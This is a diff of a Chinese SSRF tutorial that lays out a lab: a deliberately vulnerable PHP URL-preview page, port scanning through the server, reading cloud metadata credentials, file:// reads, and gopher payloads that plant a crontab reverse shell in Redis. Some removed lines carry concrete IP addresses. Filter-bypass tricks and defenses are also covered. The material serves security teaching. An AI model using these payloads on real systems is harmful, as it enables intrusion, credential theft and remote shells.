@@ -1,219 +1,200 @@
-SSRF
+SSRF 服务端请求伪造
 ========================================
 
-简介
+本节导学
 ----------------------------------------
-服务端请求伪造（Server Side Request Forgery, SSRF）指的是攻击者在未能取得服务器所有权限时，利用服务器漏洞以服务器的身份发送一条构造好的请求给服务器所在内网。SSRF攻击通常针对外部网络无法直接访问的内部系统。
+- 学完能做到：在一个只提供“URL 预览”的站点上，借服务器的身份完成四件事——确认它替我们出网、探测内网端口、读云元数据、用 gopher 打内网 Redis。
+- 前置知识：HTTP 报文结构（见 basic/web）、私有地址段与常见端口（见 basic/os）、Redis 的几条基础命令。
+- 真实工作中的位置：SSRF 常是从外网进内网的第一跳，评审必查。价值不在回显的几个字节，而在服务器背后那张内网。
 
-漏洞危害
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-SSRF可以对外网、服务器所在内网、本地进行端口扫描，攻击运行在内网或本地的应用，或者利用File协议读取本地文件。
-
-内网服务防御相对外网服务来说一般会较弱，甚至部分内网服务为了运维方便并没有对内网的访问设置权限验证，所以存在SSRF时，通常会造成较大的危害。
-
-利用方式
+原理
 ----------------------------------------
-SSRF利用存在多种形式以及不同的场景，针对不同场景可以使用不同的利用和绕过方式。
+SSRF（Server Side Request Forgery）就是：应用把“地址”当参数收下，再让服务端把地址取回来。取回来的动作发生在服务器所在的网络里，那个位置比攻击者好得多——能连 127.0.0.1，能连 10.0.0.0/8，能连云厂商的元数据地址。
 
-以curl为例, 可以使用dict协议操作Redis、file协议读文件、gopher协议反弹Shell等功能，常见的Payload如下：
+类比：你在写字楼访客区，前台有内线电话。你报一个分机号，前台替你拨通，再把对面的回答转述给你。你能打到哪，取决于前台的电话权限，不取决于你自己。
 
-:: 
+因果链：
+1. 业务需要一个接受地址的功能：图片抓取、URL 预览、Webhook 回调、RSS 订阅、远程导入、PDF 渲染、头像链接。
+2. 开发者把这个地址直接交给 HTTP 客户端，没有“解析后再校验”这一步。
+3. 客户端不止支持 http/https，还支持 file、gopher、dict、ftp，也不拒绝回环与私有地址。
+4. 于是“取一个 URL”退化成“以服务器身份发任意请求”，连不是 HTTP 的 TCP 数据都能塞进去。
 
-    curl -vvv 'dict://127.0.0.1:6379/info'
+常见危险函数：PHP 侧 ``file_get_contents``、``fsockopen``、``curl_exec``、``readfile``；Python 侧 ``requests.get``、``urllib.request.urlopen``；Java 侧 ``HttpURLConnection``、``RestTemplate``。凡是“把用户给的地址取回来”的代码都是候选点。
 
-    curl -vvv 'file:///etc/passwd' 
-
-    # * 注意: 链接使用单引号，避免$变量问题
-
-    curl -vvv 'gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aflushall%0d%0a*3%0d%0a$3%0d%0aset%0d%0a$1%0d%0a1%0d%0a$64%0d%0a%0d%0a%0a%0a*/1 * * * * bash -i >& /dev/tcp/103.21.140.84/6789 0>&1%0a%0a%0a%0a%0a%0d%0a%0d%0a%0d%0a*4%0d%0a$6%0d%0aconfig%0d%0a$3%0d%0aset%0d%0a$3%0d%0adir%0d%0a$16%0d%0a/var/spool/cron/%0d%0a*4%0d%0a$6%0d%0aconfig%0d%0a$3%0d%0aset%0d%0a$10%0d%0adbfilename%0d%0a$4%0d%0aroot%0d%0a*1%0d%0a$4%0d%0asave%0d%0aquit%0d%0a' 
-
-相关危险函数
+分类与判断
 ----------------------------------------
-SSRF涉及到的危险函数主要是网络访问，支持伪协议的网络读取。以PHP为例，涉及到的函数有 ``file_get_contents()`` / ``fsockopen()`` / ``curl_exec()`` 等。
+按反馈方式分（最影响打法）：
+- 回显型：响应体直接返回目标内容。判据是换 URL 后返回体内容跟着变，且内容是内网页面。
+- 半回显型：只回显状态码、长度、错误信息或耗时。判据是这些指标随目标端口变化。
+- 盲型：什么都不返回。判据是只能靠自己的服务器收到连接、或靠时间延迟来判定。
 
-过滤绕过
+按可控协议分：只有 http/https 时仍能打内网 HTTP 服务；支持 file 就等于半个任意文件读取；支持 gopher/dict 就能封装任意 TCP 流量，Redis、MySQL、FastCGI 都能打。
+
+按注入位置分：查询参数与 JSON 字段里的 URL、Webhook 与回调地址、文件导入的远程地址、PDF/截图渲染目标页，以及被后端拿去“回访”的 ``Referer``、``X-Forwarded-Host``。
+
+前置知识速查
 ----------------------------------------
+1. 地址段：``10.0.0.0/8``、``172.16.0.0/12``、``192.168.0.0/16``、``127.0.0.0/8``、``169.254.0.0/16`` 属于链路本地、云元数据就在这里，另外还有 ``100.64.0.0/10``、``::1``。
+2. 端口到服务：6379 Redis、2375 Docker API、9200 Elasticsearch、3306 MySQL、11211 Memcached、9000 FastCGI、10250 kubelet。
+3. 元数据地址：AWS/Azure/GCP 都是 ``http://169.254.169.254/``，阿里云是 ``http://100.100.100.200/``，腾讯云是 ``http://metadata.tencentyun.com/``，各有必带头。
+4. gopher 规则：``gopher://HOST:PORT/_`` 后接“一次请求的全部字节”；行尾用 ``%0d%0a``；它会吞掉第一个字节，故用下划线占位；发送前再编码一层，``%`` 要写成 ``%25``。
+5. URL 解析：``http://a@b/`` 中 userinfo 是 a、host 是 b；``#`` 之后是 fragment，不发给服务端。
 
-更改IP地址写法
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-一些开发者会通过对传过来的URL参数进行正则匹配的方式来过滤掉内网IP，如采用如下正则表达式：
-
-- ``^10(\.([2][0-4]\d|[2][5][0-5]|[01]?\d?\d)){3}$``
-- ``^172\.([1][6-9]|[2]\d|3[01])(\.([2][0-4]\d|[2][5][0-5]|[01]?\d?\d)){2}$``
-- ``^192\.168(\.([2][0-4]\d|[2][5][0-5]|[01]?\d?\d)){2}$``
-
-对于这种过滤我们采用改编IP的写法的方式进行绕过，例如192.168.0.1这个IP地址可以被改写成：
-
-- 8进制格式：0300.0250.0.1
-- 16进制格式：0xC0.0xA8.0.1
-- 10进制整数格式：3232235521
-- 16进制整数格式：0xC0A80001
-- 合并后两位：1.1.278 / 1.1.755
-- 合并后三位：1.278 / 1.755 / 3.14159267
-
-另外IP中的每一位，各个进制可以混用。
-
-访问改写后的IP地址时，Apache会报400 Bad Request，但Nginx、MySQL等其他服务仍能正常工作。
-
-另外，0.0.0.0这个IP可以直接访问到本地，也通常被正则过滤遗漏。
-
-使用解析到内网的域名
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-如果服务端没有先解析IP再过滤内网地址，我们就可以使用localhost等解析到内网的域名。
-
-另外 ``xip.io`` 提供了一个方便的服务，这个网站的子域名会解析到对应的IP，例如192.168.0.1.xip.io，解析到192.168.0.1。
-
-利用解析URL所出现的问题
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-在某些情况下，后端程序可能会对访问的URL进行解析，对解析出来的host地址进行过滤。这时候可能会出现对URL参数解析不当，导致可以绕过过滤。
-
-比如 ``http://www.baidu.com@192.168.0.1/`` 当后端程序通过不正确的正则表达式（比如将http之后到com为止的字符内容，也就是www.baidu.com，认为是访问请求的host地址时）对上述URL的内容进行解析的时候，很有可能会认为访问URL的host为www.baidu.com，而实际上这个URL所请求的内容都是192.168.0.1上的内容。
-
-利用跳转
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-如果后端服务器在接收到参数后，正确的解析了URL的host，并且进行了过滤，我们这个时候可以使用跳转的方式来进行绕过。
-
-可以使用如 http://httpbin.org/redirect-to?url=http://192.168.0.1 等服务跳转，但是由于URL中包含了192.168.0.1这种内网IP地址，可能会被正则表达式过滤掉，可以通过短地址的方式来绕过。
-
-常用的跳转有302跳转和307跳转，区别在于307跳转会转发POST请求中的数据等，但是302跳转不会。
-
-通过各种非HTTP协议
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-如果服务器端程序对访问URL所采用的协议进行验证的话，可以通过非HTTP协议来进行利用。
-
-比如通过gopher，可以在一个url参数中构造POST或者GET请求，从而达到攻击内网应用的目的。例如可以使用gopher协议对与内网的Redis服务进行攻击，可以使用如下的URL：
+环境准备
+----------------------------------------
+做一个本地 URL 预览服务当靶子，故意不做校验，存成 ``preview.php``：
 
 ::
 
-    gopher://127.0.0.1:6379/_*1%0d%0a$8%0d%0aflushall%0d%0a*3%0d%0a$3%0d%0aset%0d%0a$1%0d%0a1%0d%0a$64%0d%0a%0d%0a%0a%0a*/1* * * * bash -i >& /dev/tcp/172.19.23.228/23330>&1%0a%0a%0a%0a%0a%0d%0a%0d%0a%0d%0a*4%0d%0a$6%0d%0aconfig%0d%0a$3%0d%0aset%0d%0a$3%0d%0adir%0d%0a$16%0d%0a/var/spool/cron/%0d%0a*4%0d%0a$6%0d%0aconfig%0d%0a$3%0d%0aset%0d%0a$10%0d%0adbfilename%0d%0a$4%0d%0aroot%0d%0a*1%0d%0a$4%0d%0asave%0d%0aquit%0d%0a
+    <?php
+    $u = $_GET['url'];
+    echo file_get_contents($u);
+    ?>
 
-除了gopher协议，File协议也是SSRF中常用的协议，该协议主要用于访问本地计算机中的文件，我们可以通过类似 ``file:///path/to/file`` 这种格式来访问计算机本地文件。使用file协议可以避免服务端程序对于所访问的IP进行的过滤。例如我们可以通过 ``file:///d:/1.txt`` 来访问D盘中1.txt的内容。
-
-DNS Rebinding
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-一个常用的防护思路是：对于用户请求的URL参数，首先服务器端会对其进行DNS解析，然后对于DNS服务器返回的IP地址进行判断，如果在黑名单中，就禁止该次请求。
-
-但是在整个过程中，第一次去请求DNS服务进行域名解析到第二次服务端去请求URL之间存在一个时间差，利用这个时间差，可以进行DNS重绑定攻击。
-
-要完成DNS重绑定攻击，我们需要一个域名，并且将这个域名的解析指定到我们自己的DNS Server，在我们的可控的DNS Server上编写解析服务，设置TTL时间为0。这样就可以进行攻击了，完整的攻击流程为：
-
-- 服务器端获得URL参数，进行第一次DNS解析，获得了一个非内网的IP
-- 对于获得的IP进行判断，发现为非黑名单IP，则通过验证
-- 服务器端对于URL进行访问，由于DNS服务器设置的TTL为0，所以再次进行DNS解析，这一次DNS服务器返回的是内网地址。
-- 由于已经绕过验证，所以服务器端返回访问内网资源的结果。
-
-随着 DNS Rebinding 技术不断发展，也有一些新的攻击方式：
-
-- 一个响应中，同时回复多个IP请求，包含公网和内网IP
-- 对于浏览器同时请求A记录和AAAA记录的情况，先回复合法的IPv6地址，一段时间后回复内网IPv4地址
-
-利用IPv6
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-有些服务没有考虑IPv6的情况，但是内网又支持IPv6，则可以使用IPv6的本地IP如 ``[::]`` ``0000::1`` 或IPv6的内网域名来绕过过滤。
-
-
-利用IDN
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-一些网络访问工具如Curl等是支持国际化域名（Internationalized Domain Name，IDN）的，国际化域名又称特殊字符域名，是指部分或完全使用特殊的文字或字母组成的互联网域名。
-
-在这些字符中，部分字符会在访问时做一个等价转换，例如 ``ⓔⓧⓐⓜⓟⓛⓔ.ⓒⓞⓜ`` 和 ``example.com`` 等同。利用这种方式，可以用 ``① ② ③ ④ ⑤ ⑥ ⑦ ⑧ ⑨ ⑩`` 等字符绕过内网限制。
-
-可能的利用点
-----------------------------------------
-
-内网服务
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-- Apache Hadoop远程命令执行
-- axis2-admin部署Server命令执行
-- Confluence SSRF
-- counchdb WEB API远程命令执行
-- dict
-- docker API远程命令执行
-- Elasticsearch引擎Groovy脚本命令执行
-- ftp / ftps（FTP爆破）
-- glassfish任意文件读取和war文件部署间接命令执行
-- gopher
-- HFS远程命令执行
-- http、https
-- imap/imaps/pop3/pop3s/smtp/smtps（爆破邮件用户名密码） 
-- Java调试接口命令执行
-- JBOSS远程Invoker war命令执行
-- Jenkins Scripts接口命令执行
-- ldap
-- mongodb
-- php_fpm/fastcgi 命令执行
-- rtsp - smb/smbs（连接SMB）
-- sftp
-- ShellShock 命令执行
-- Struts2 命令执行
-- telnet
-- tftp（UDP协议扩展）
-- tomcat命令执行
-- WebDav PUT上传任意文件
-- WebSphere Admin可部署war间接命令执行
-- zentoPMS远程命令执行
-
-Redis利用
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-- 写ssh公钥
-- 写crontab
-- 写WebShell
-- Windows写启动项
-- 主从复制加载 .so 文件
-- 主从复制写无损文件
-
-云主机
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-在AWS、Google等云环境下，通过访问云环境的元数据API或管理API，在部分情况下可以实现敏感信息等效果。云上 SSRF 的最高价值是拿到实例绑定的临时凭据，进而以该身份调用云 API。
-
-常见元数据地址与访问要求：
-
-- AWS：``http://169.254.169.254/latest/meta-data/``，IMDSv1 可直接 GET；IMDSv2 需要先 ``PUT /latest/api/token`` 取 token，并在后续请求中带上 ``X-aws-ec2-metadata-token``
-- Azure：``http://169.254.169.254/metadata/instance?api-version=2021-02-01``，必须带 ``Metadata: true`` 头
-- GCP：``http://metadata.google.internal/computeMetadata/v1/``，必须带 ``Metadata-Flavor: Google`` 头
-- 阿里云：``http://100.100.100.200/latest/meta-data/``
-- 腾讯云：``http://metadata.tencentyun.com/latest/meta-data/``
+再起内网靶子与接收端：
 
 ::
 
-    # AWS 实例角色凭据
-    curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/
-    curl -s http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE_NAME
+    php -S 0.0.0.0:PORT -t .            # 靶场
+    docker run -d -p 6379:6379 redis:6  # 模拟内网 Redis
+    nc -lvnp PORT                       # 看服务器有没有连我
 
-    # GCP 服务账号令牌
-    curl -s -H "Metadata-Flavor: Google" \
-        http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+就绪判据：取 ``http://example.com/`` 能拿到 HTML；取 ``http://127.0.0.1:6379/`` 能拿到 ``-ERR unknown command`` 一类响应，说明它连内网也不拦。
 
-由于部分过滤只基于 URL 关键字，实践中还会用到：十进制/八进制 IP、IPv6 映射地址、``@`` 与 ``#`` 混淆、DNS 解析到内网、302 跳转、gopher 封装任意 TCP 流量。云环境的防御也依赖这些细节：强制 IMDSv2、把 hop limit 设为 1（阻断容器访问）、在应用层禁止任意 URL。
-
-Kubernetes 环境
-~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
-容器内的 SSRF 除了云元数据，还能触达集群内部：
-
-- ``https://kubernetes.default.svc/api``：使用挂载的 ServiceAccount Token 访问 API Server
-- ``/var/run/secrets/kubernetes.io/serviceaccount/token``：若存在文件读取，可直接取得令牌
-- kubelet（``:10250``）、etcd（``:2379``）、Dashboard、metrics 等内部组件
-- 通过 ``file://`` 读取本地文件，进一步获取 kubeconfig 或云凭据
-
-防御方式
+分步实操
 ----------------------------------------
-- 过滤返回的信息
-- 统一错误信息
-- 限制请求的端口
-- 禁止不常用的协议
-- 对DNS Rebinding，考虑使用DNS缓存或者Host白名单
-- 使用协议与域名白名单，而不是黑名单关键字；只允许明确的外部域名
-- 在解析后校验目标 IP，禁止私网、回环、链路本地（``169.254.0.0/16``）与云元数据地址
-- 禁止跟随重定向，或对每一跳重新做校验
-- 出网统一走代理，代理侧做域名白名单与审计
-- 云上强制 IMDSv2、限制 hop limit，业务容器不挂载实例角色
-- 对图片、Webhook、URL 预览一类的功能单独隔离运行，使用一次性出口 IP
+Step 1：确认出网点
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+让服务器请求属于我们自己的地址，看它发不发请求。
+
+::
+
+    GET /preview.php?url=http://ATTACKER_HOST:PORT/ HTTP/1.1
+    Host: TARGET
+
+应看到：``nc`` 侧出现连接，首行 ``GET / HTTP/1.1``，``User-Agent`` 是 ``curl/7.x`` 或 ``python-requests/2.x``。
+判读：拿到连接说明出网可控，User-Agent 暴露后端客户端，选绕过字典要用它。没连接就看时间，指向关闭端口若明显超时，仍是盲型。
+
+Step 2：探测内网端口
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+固定主机遍历端口，用响应差异判断开没开。
+
+::
+
+    for p in $(seq 1 1024); do curl -s -o /dev/null \
+      -w "$p %{http_code} %{size_download} %{time_total}\n" \
+      "http://TARGET/preview.php?url=http://127.0.0.1:$p/"; done
+
+应看到：开着的端口有内容或非 0 长度；关闭的端口返回 ``Connection refused``，耗时毫秒级。
+判读：“拒绝且极快”是端口关闭，“超时”是被防火墙丢包。扫到 6379 有 Redis 错误回显，说明协议层直达，可以上 gopher。
+
+Step 3：读云元数据
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+把目标换成元数据地址，取实例绑定的临时凭据。
+
+::
+
+    url=http://169.254.169.254/latest/meta-data/
+    url=http://169.254.169.254/latest/meta-data/iam/security-credentials/
+    url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ROLE_NAME
+
+    # IMDSv2 要先取令牌，且必须用 PUT
+    PUT /latest/api/token HTTP/1.1
+    Host: 169.254.169.254
+    X-aws-ec2-metadata-token-ttl-seconds: 21600
+
+    # Azure 必须带 Metadata: true，GCP 必须带 Metadata-Flavor: Google
+    url=http://169.254.169.254/metadata/instance?api-version=2021-02-01
+    url=http://metadata.google.internal/computeMetadata/v1/instance/service-accounts/default/token
+
+应看到：目录列表、实例 ID、可用区，或一段带 ``AccessKeyId``、``SecretAccessKey``、``Token`` 的 JSON。
+判读：拿到临时凭据立刻验证身份，别急着写报告。只能控 URL、不能控方法与头的注入点打不了 IMDSv2，只剩回环与内网服务可打。本地没有真实元数据，可用一行假服务练 URL 构造与回显判读：
+
+::
+
+    while true; do printf 'HTTP/1.1 200 OK\r\nContent-Length: 12\r\n\r\nROLE_NAME_OK' | nc -l -p PORT; done
+
+Step 4：用 file 读本机文件
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+绕开所有 IP 与域名过滤，直接读文件系统。
+
+::
+
+    url=file:///etc/passwd
+    url=file:///c:/windows/win.ini
+    url=file:///proc/self/environ
+
+应看到：文件原文。能读 ``/proc/self/environ`` 时，往往顺带拿到环境变量里的数据库口令与云凭据。
+判读：``file_get_contents`` 与 curl 都支持 file，前提是没被 ``allow_url_fopen`` 或 ``CURLOPT_PROTOCOLS`` 关掉。能读说明只做了域名黑名单，对协议没设限。
+
+Step 5：用 gopher 打 Redis
+~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~~
+把 Redis 命令按 RESP 协议拼成一行交给 gopher，在无认证 Redis 上写定时任务。先本地直连确认语义：
+
+::
+
+    redis-cli -h 127.0.0.1 config set dir /var/spool/cron/
+    redis-cli -h 127.0.0.1 config set dbfilename root
+    redis-cli -h 127.0.0.1 set x "\n\n*/1 * * * * bash -i >& /dev/tcp/ATTACKER_HOST/ATTACKER_PORT 0>&1\n\n"
+    redis-cli -h 127.0.0.1 save
+
+再压成 gopher 一行——每条命令 ``*N`` 起头、参数 ``$len`` 起头、行尾 ``%0d%0a``，整行 URL 编码后放进 ``url=``：
+
+::
+
+    gopher://127.0.0.1:6379/_%2A1%0D%0A%248%0D%0Aflushall%0D%0A%2A3%0D%0A%243%0D%0Aset%0D%0A%241%0D%0A1%0D%0A%2464%0D%0A%0A%0A%2A%2F1%20%2A%20%2A%20%2A%20%2A%20bash%20-i%20%3E%26%20%2Fdev%2Ftcp%2FATTACKER_HOST%2FATTACKER_PORT%200%3E%261%0A%0A%0D%0A%2A4%0D%0A%246%0D%0Aconfig%0D%0A%243%0D%0Aset%0D%0A%243%0D%0Adir%0D%0A%2416%0D%0A%2Fvar%2Fspool%2Fcron%2F%0D%0A%2A4%0D%0A%246%0D%0Aconfig%0D%0A%243%0D%0Aset%0D%0A%2410%0D%0Adbfilename%0D%0A%244%0D%0Aroot%0D%0A%2A1%0D%0A%244%0D%0Asave%0D%0A%2A1%0D%0A%244%0D%0Aquit%0D%0A
+
+应看到 ``+OK`` 一类返回；盲打则以“文件是否被写进去”为判据。
+判读：gopher 报错通常是三件事之一——少编码一层、行尾用了 ``\n`` 而不是 ``%0d%0a``、首字节被吞导致 RESP 解析失败。Redis 6 以上默认开保护模式，实验环境先关掉。
+
+绕过清单
+----------------------------------------
+IP 写法变形（绕过私有段正则）：
+
+::
+
+    192.168.0.1 -> 0300.0250.0.1     八进制
+    192.168.0.1 -> 0xC0.0xA8.0.1     十六进制
+    192.168.0.1 -> 3232235521        十进制整数
+    192.168.0.1 -> 0xC0A80001        十六进制整数
+    127.0.0.1   -> 127.1 / 0x7f.1    合并位、进制混用
+    http://0.0.0.0:PORT/             常被正则遗漏，直接打本地
+
+- 域名解析：``127.0.0.1.nip.io``、``127.0.0.1.sslip.io`` 直接解析到内网地址，先用 ``dig`` 确认再上；``localhost`` 也常被漏掉。
+- URL 解析歧义：``http://example.com@127.0.0.1/``、``http://127.0.0.1#@example.com/``、``http://127.0.0.1\@example.com/``，判据是看过滤代码取的是哪一段。
+- 跳转与非 HTTP 协议：302 不转发 POST 体、307 转发，POST 型 SSRF 要用 307，短地址可把内网 IP 藏起来；先用 ``dict://127.0.0.1:6379/info`` 做低成本验证，再用 ``gopher://`` 打完整攻击链。
+- DNS Rebinding：第一次解析给公网 IP 过校验，第二次解析给 127.0.0.1 打目标，TTL 设 0，赌校验与请求之间的时间差。
+- IPv6 与重定向：``http://[::1]:PORT/``、``http://[::ffff:127.0.0.1]/``；允许跟随跳转却不逐跳复查 IP 是最常见的实现缺陷。
+
+验证与判读
+----------------------------------------
+成功的最小证据链：自己的服务器收到请求（出网可控）→ 内网端口响应有差异（可达）→ 拿到只有内网才有的内容（越权）。
+失败时先查三件事：协议是否被限定，试 ``file://``、``dict://`` 是否同样失败；有没有“先解析再校验”，换域名、换跳转、换 IP 写法各试一次；出网是否只放行特定端口，换 80/443 与自定义端口比耗时。
+
+常见坑
+----------------------------------------
+- curl 成功、脚本失败：``url=`` 没做 URL 编码，``&`` 被外层参数吃掉了。
+- gopher 拼对了却报错：漏了开头的下划线占位，第一个字节被吞。
+- 返回 200 却是登录页：那是内网服务默认页，不代表有权限，要打接口而不是首页。
+- 元数据返回 401/403：IMDSv2 或缺少必带头，先确认版本再判断“没有漏洞”。
+- 扫端口全超时：目标只允许特定域名，先测出一个已知可达域名再考虑 DNS Rebinding。
+
+练习
+----------------------------------------
+1. 在本地 preview 服务上扫 127.0.0.1 的三个开放端口，说明用什么特征区分“关闭”与“过滤”。
+2. 用 ``file://`` 读出 ``/etc/passwd``，再想想为什么有些实现只挡了 file 却漏了 gopher。
+3. 把 Step 5 的 payload 改写成“写 SSH 公钥”的版本，写出每条命令的 RESP 编码。
+4. 给目标加一条“只允许 http/https、host 不含 127.0.0.1”的过滤，再绕过它（提示：域名解析 + 302）。
+5. 设计一条检测规则：什么样的出网行为组合最像 SSRF 而不是正常业务。
+
+小结
+----------------------------------------
+原理是“服务端替攻击者发请求”，判据是“响应或耗时随目标变化”，动作是“确认出网 → 探端口 → 读元数据 → gopher 打内网服务”。
+防御主线只有一条：解析后校验 IP、协议与端口白名单、禁止跟随跳转、出网统一走代理并审计。
 
 参考链接
 ----------------------------------------
-- `SSRF漏洞分析与利用 <http://www.91ri.org/17111.html>`_
-- `A New Era Of SSRF <https://www.blackhat.com/docs/us-17/thursday/us-17-Tsai-A-New-Era-Of-SSRF-Exploiting-URL-Parser-In-Trending-Programming-Languages.pdf>`_
-- `php ssrf technique <https://medium.com/secjuice/php-ssrf-techniques-9d422cb28d51>`_
-- `谈一谈如何在Python开发中拒绝SSRF漏洞 <https://www.leavesongs.com/PYTHON/defend-ssrf-vulnerable-in-python.html>`_
-- `SSRF Tips <http://blog.safebuff.com/2016/07/03/SSRF-Tips/>`_
-- `SSRF in PHP <https://joychou.org/web/phpssrf.html>`_
+- `PortSwigger SSRF <https://portswigger.net/web-security/ssrf>`_
+- `A New Era of SSRF（Black Hat USA 2017） <https://www.blackhat.com/docs/us-17/thursday/us-17-Tsai-A-New-Era-Of-SSRF-Exploiting-URL-Parser-In-Trending-Programming-Languages.pdf>`_
+- `OWASP SSRF Prevention Cheat Sheet <https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Request_Forgery_Prevention_Cheat_Sheet.html>`_
+- `谈一谈如何在 Python 开发中拒绝 SSRF 漏洞 <https://www.leavesongs.com/PYTHON/defend-ssrf-vulnerable-in-python.html>`_
